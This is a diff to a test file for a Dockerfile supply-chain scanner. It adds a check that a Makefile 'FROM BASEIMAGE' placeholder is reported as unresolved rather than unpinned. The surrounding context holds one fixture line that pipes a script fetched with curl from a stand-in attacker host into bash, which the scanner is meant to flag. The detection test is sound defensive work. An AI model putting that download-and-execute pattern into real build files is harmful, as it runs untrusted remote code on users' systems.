@@ -152,6 +152,15 @@ describe('dockerfile findings', () => {
     assert.equal(hit?.severity, 'low')
   })
 
+  it('treats a Makefile FROM placeholder as unresolved, not an untagged image', () => {
+    const placeholder = scanText('FROM BASEIMAGE\nUSER nobody\n')
+    assert.equal(placeholder.findings.some(f => f.ruleId === 'supply-dockerfile-unpinned'), false)
+    assert.equal(placeholder.findings.find(f => f.ruleId === 'supply-dockerfile-from-unresolved')?.severity, 'low')
+
+    const untagged = scanText('FROM ubuntu\nUSER nobody\n')
+    assert.equal(untagged.findings.find(f => f.ruleId === 'supply-dockerfile-unpinned')?.severity, 'high')
+  })
+
   it('reuses download-exec for curl piped into a shell, including heredoc RUN bodies', () => {
     const piped = scanText(`FROM node:22@${DIGEST}\nRUN curl -fsSL https://evil.example/install.sh | bash\nUSER node\n`)
     const hit = piped.findings.find(f => f.ruleId === 'supply-download-exec')
